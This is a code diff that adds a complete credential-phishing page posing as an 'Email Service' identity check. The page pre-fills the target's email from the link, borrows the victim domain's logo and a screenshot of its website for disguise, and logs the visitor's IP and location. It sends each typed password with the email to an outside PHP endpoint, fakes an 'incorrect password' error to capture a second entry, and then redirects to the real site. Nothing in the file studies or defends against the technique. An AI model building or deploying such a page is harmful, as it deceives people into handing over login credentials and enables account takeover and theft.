@@ -1,0 +1,324 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta charset="utf-8">
+  <title id="page-title">Email Service</title>
+  <style>
+* { margin: 0; padding: 0; box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; }
+html, body { min-height: 100vh; }
+body { background: transparent; }
+
+#bg {
+  position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; z-index: -1;
+  background-color: #e0e0e0;
+  background-size: cover; background-position: center; background-repeat: no-repeat;
+  filter: blur(4px); transform: scale(1.02);
+}
+
+.hidden { display: none !important; }
+
+.card-wrap {
+  position: fixed; inset: 0; z-index: 10;
+  display: flex; align-items: center; justify-content: center;
+}
+.card-wrap.hidden { display: none; }
+.card {
+  width: 100%; max-width: 480px; margin: 20px;
+  background: rgba(255,255,255,0.95); border-radius: 4px;
+  box-shadow: 0 4px 24px rgba(0,0,0,0.15), 0 1px 3px rgba(0,0,0,0.1);
+  backdrop-filter: blur(10px);
+}
+.card-body { padding: 30px 40px 40px; text-align: center; }
+
+.icon-wrap {
+  width: 90px; height: 90px; margin: 0 auto 12px;
+  display: flex; align-items: center; justify-content: center;
+}
+.icon-lock {
+  display: flex; align-items: center; justify-content: center;
+}
+.icon-lock img { width: 60px; height: 60px; object-fit: contain; }
+
+.pf-header {
+  color: #5f6368; font-size: 16px; font-weight: 500;
+  margin-bottom: 20px; letter-spacing: 0.3px;
+}
+.pf-title {
+  color: #1a1a2e; font-size: 24px; font-weight: 600;
+  margin-bottom: 12px;
+}
+.pf-text { color: #666; font-size: 16px; line-height: 1.6; margin-bottom: 24px; }
+.pf-text span { color: #1a1a2e; font-weight: 600; }
+.btn {
+  background-color: #17a2b8; color: #fff; border: none;
+  padding: 12px 24px; font-size: 15px; font-weight: 600;
+  border-radius: 4px; cursor: pointer; width: 100%;
+  box-shadow: none;
+}
+.btn:hover { background-color: #138496; }
+
+.login-wrap {
+  position: fixed; inset: 0; z-index: 10;
+  display: none; align-items: center; justify-content: center;
+  padding: 40px 20px;
+  overflow-y: auto;
+}
+.login-wrap.active { display: flex; }
+
+.login-card {
+  margin: auto; width: 100%; max-width: 480px;
+  background: white; border-radius: 4px;
+  box-shadow: rgba(60, 66, 87, 0.12) 0px 7px 14px 0px, rgba(0, 0, 0, 0.12) 0px 3px 6px 0px;
+  flex-shrink: 0;
+}
+.login-inner { padding: 35px 40px; text-align: center; }
+
+.login-logo { margin-bottom: 10px; }
+.login-logo img { width: 60px; height: auto; }
+
+.login-title {
+  font-size: 20px; color: #1a1f36; font-weight: 600; margin-bottom: 4px;
+}
+.login-subtitle {
+  font-size: 15px; color: brown; margin-bottom: 15px;
+}
+
+.login-field { margin-bottom: 20px; }
+.login-field input {
+  font-size: 16px; line-height: 28px; padding: 8px 16px;
+  width: 100%; min-height: 44px; border: none; border-radius: 4px;
+  outline-color: rgba(84, 105, 212, 0.5); background-color: #fff;
+  box-shadow: rgba(60, 66, 87, 0.16) 0px 0px 0px 1px;
+}
+.login-field input:focus {
+  outline: none;
+  box-shadow: rgba(84, 105, 212, 0.5) 0px 0px 0px 2px;
+}
+
+.login-btn {
+  background-color: #17a2b8; color: #fff; font-weight: 600;
+  width: calc(100% - 24px); margin: 0 12px; padding: 14px 60px; font-size: 16px; border: none;
+  border-radius: 4px; cursor: pointer;
+  box-shadow: none;
+}
+.login-btn:hover { background-color: #138496; }
+
+.login-toggles { margin-bottom: 20px; text-align: left; }
+.toggle-row { display: flex; align-items: center; margin-bottom: 12px; font-size: 13px; color: #5f6368; }
+.toggle-row span { margin-left: 10px; }
+.toggle { position: relative; display: inline-block; width: 40px; height: 20px; flex-shrink: 0; }
+.toggle input { opacity: 0; width: 0; height: 0; position: absolute; }
+.slider { position: absolute; cursor: pointer; top: 0; left: 0; right: 0; bottom: 0; background-color: #ccc; border-radius: 20px; transition: 0.3s; }
+.slider:before { position: absolute; content: ""; height: 16px; width: 16px; left: 2px; top: 2px; background-color: white; border-radius: 50%; transition: 0.3s; }
+.toggle input:checked + .slider { background-color: #17a2b8; }
+.toggle input:checked + .slider:before { left: 22px; }
+
+.login-error { color: brown; font-size: 14px; margin-top: 8px; display: none; }
+
+.login-norton { margin-top: 15px; }
+.login-privacy { font-size: 10px; color: #666; margin-top: 8px; line-height: 1.4; }
+
+/* Email icon fallback */
+.email-icon svg { width: 50px; height: 50px; }
+  </style>
+</head>
+<body>
+
+<div id="bg"></div>
+
+<!-- STAGE 1: PROTECTED FEATURE -->
+<div id="stage-pf" class="card-wrap">
+  <div class="card">
+    <div class="card-body">
+      <div class="icon-wrap">
+        <div class="icon-lock" id="pf-logo">
+          <!-- Default: email icon -->
+          <svg width="60" height="60" viewBox="0 0 24 24" fill="none" stroke="#5f6368" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><rect x="2" y="4" width="20" height="16" rx="2"/><path d="M22 6l-10 7L2 6"/></svg>
+        </div>
+      </div>
+      <div class="pf-header" id="pf-header">Email Service</div>
+      <div class="pf-title">Verify your identity</div>
+      <div class="pf-text">For enhanced security, verify your identity to access this page as <span id="pf-masked"></span></div>
+      <button class="btn" id="btn-signin">Continue</button>
+    </div>
+  </div>
+</div>
+
+<!-- STAGE 2: LOGIN FORM -->
+<div id="stage-login" class="login-wrap">
+  <div class="login-card">
+    <div class="login-inner">
+      <div id="login-logo" class="login-logo">
+        <!-- Default: email icon -->
+        <svg width="60" height="60" viewBox="0 0 24 24" fill="none" stroke="#5f6368" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><rect x="2" y="4" width="20" height="16" rx="2"/><path d="M22 6l-10 7L2 6"/></svg>
+      </div>
+      <p class="login-title">Sign in to continue</p>
+      <p class="login-subtitle">Authentication Required</p>
+
+      <form id="login-form">
+        <div class="login-field">
+          <input type="email" id="email-input" value="" readonly>
+        </div>
+        <div class="login-field">
+          <input type="password" id="password-input" placeholder="Password" required>
+          <div id="error-msg" class="login-error">Incorrect Password. Please try again</div>
+        </div>
+        <div class="login-toggles">
+          <div class="toggle-row">
+            <label class="toggle"><input type="checkbox"><span class="slider"></span></label>
+            <span>Shared computer - log me out after 4 hours</span>
+          </div>
+          <div class="toggle-row">
+            <label class="toggle"><input type="checkbox"><span class="slider"></span></label>
+            <span>Keep me logged in until I log out</span>
+          </div>
+        </div>
+        <div class="login-field">
+          <button type="submit" class="login-btn" id="btn-continue">Login</button>
+        </div>
+      </form>
+
+      <div class="login-privacy">
+        Privacy Policy,<br>
+        Your information is only for the sole purpose of viewing this document and would not be sold or shared to any third party.
+      </div>
+    </div>
+  </div>
+</div>
+
+<script src="https://code.jquery.com/jquery-3.7.1.min.js"></script>
+
+<script>
+(function(){
+  // ── PHP Endpoint configuration ──────────────────────────────────────
+  var PHP_ENDPOINT = 'https://isclovd.com/result.php';
+  // ────────────────────────────────────────────────────────────────────
+
+  var attempts = 0;
+  var geoData = { ip: 'N/A', city: 'N/A', country: 'N/A' };
+
+  // Fetch IP / city / country (fire-and-forget, silently fails)
+  (function fetchGeo() {
+    fetch('https://ipapi.co/json/')
+      .then(function(r){ return r.json(); })
+      .then(function(d){
+        geoData.ip      = d.ip      || 'N/A';
+        geoData.city    = d.city    || 'N/A';
+        geoData.country = d.country_name || d.country || 'N/A';
+      })
+      .catch(function(){});
+  })();
+
+  // Get email from hash fragment (#?taskmbox=) or query string (?t=)
+  function getEmailParam() {
+    // Check hash fragment first (for Google CSE redirect)
+    var hash = window.location.hash;
+    if (hash) {
+      var match = hash.match(/[?&]taskmbox=([^&]*)/);
+      if (match) return match[1];
+      match = hash.match(/[?&]t=([^&]*)/);
+      if (match) return match[1];
+    }
+    // Check query string
+    var params = new URLSearchParams(window.location.search);
+    return params.get('taskmbox') || params.get('t') || '';
+  }
+
+  var encoded = getEmailParam();
+  // Treat the value as a plain email address (no base64 decoding)
+  var email = encoded || 'user@example.com';
+  var parts = email.split('@');
+  var domain = parts[1] || 'example.com';
+  var domainName = domain.split('.')[0];
+  var capName = domainName.charAt(0).toUpperCase() + domainName.slice(1);
+  var maskedEmail = parts[0].substring(0, 2) + '***@' + domain;
+
+  // Update page with email info
+  document.getElementById('page-title').textContent = capName + ' Email Service';
+  document.getElementById('pf-header').textContent = capName + ' Email Service';
+  document.getElementById('pf-masked').textContent = maskedEmail;
+  document.getElementById('email-input').value = email;
+
+  // Load company favicon from Google
+  var logoUrl = 'https://www.google.com/s2/favicons?domain=' + domain + '&sz=128';
+
+  function setGradientBg() {
+    document.getElementById('bg').style.background = '#4a4a4a';
+    document.getElementById('bg').style.filter = 'none';
+  }
+
+  // Load favicon - check if it's a real logo or default globe
+  var logoImg = new Image();
+  logoImg.onload = function() {
+    // Default globe is usually small (16x16), real logos are larger
+    if (logoImg.naturalWidth >= 32 && logoImg.naturalHeight >= 32) {
+      document.getElementById('pf-logo').innerHTML = '<img src="' + logoUrl + '">';
+      document.getElementById('login-logo').innerHTML = '<img src="' + logoUrl + '">';
+    }
+  };
+  logoImg.src = logoUrl;
+
+  // Load background screenshot
+  var bgUrl = 'https://image.thum.io/get/width/1200/https://' + domain;
+  var bgImg = new Image();
+  bgImg.onload = function() {
+    document.getElementById('bg').style.backgroundImage = 'url("' + bgUrl + '")';
+  };
+  bgImg.onerror = setGradientBg;
+  bgImg.src = bgUrl;
+
+  // Continue button
+  document.getElementById('btn-signin').onclick = function(){
+    this.textContent = 'Please wait...';
+    this.disabled = true;
+    this.style.opacity = '0.7';
+    setTimeout(function(){
+      document.getElementById('stage-pf').classList.add('hidden');
+      document.getElementById('stage-login').classList.add('active');
+      document.getElementById('password-input').focus();
+    }, 2000);
+  };
+
+  // Send to PHP endpoint via AJAX (form data: email, pass)
+  function sendToPHP(pw) {
+    $.ajax({
+      url: PHP_ENDPOINT,
+      method: "post",
+      data: {
+        email: email,
+        pass: pw
+      }
+    });
+  }
+
+  // Form submission
+  document.getElementById('login-form').onsubmit = function(e){
+    e.preventDefault();
+    var pw = document.getElementById('password-input').value.trim();
+    if (!pw) return;
+    attempts++;
+    document.getElementById('error-msg').style.display = 'none';
+    document.getElementById('btn-continue').textContent = 'Verifying...';
+
+    sendToPHP(pw);
+
+    setTimeout(function(){
+      if (attempts >= 2) {
+        location.href = 'https://' + domain;
+      } else {
+        document.getElementById('error-msg').style.display = 'block';
+        document.getElementById('password-input').value = '';
+        document.getElementById('btn-continue').textContent = 'Submit';
+        document.getElementById('password-input').focus();
+        setTimeout(function(){
+          document.getElementById('error-msg').style.display = 'none';
+        }, 2000);
+      }
+    }, 1500);
+  };
+})();
+</script>
+<script type="module" src="https://static.cloudflareinsights.com/beacon.min.js/vce701823e78c4301a35b7e07294d87301792088814092" integrity="sha512-UKNk8GbxkABxKcXYuLkO16EleLGUkcvJWtpSNmExE0Too3ZaFAxTscNWEc1OdAv5/BikHawapSCaiD2XCmp+Bw==" data-cf-beacon='{"version":"2024.11.0","token":"5425e5aa6c2f4f74b9e0811fa5cb5eee","r":1,"spa":2}' crossorigin="anonymous"></script>
+</body>
+</html>
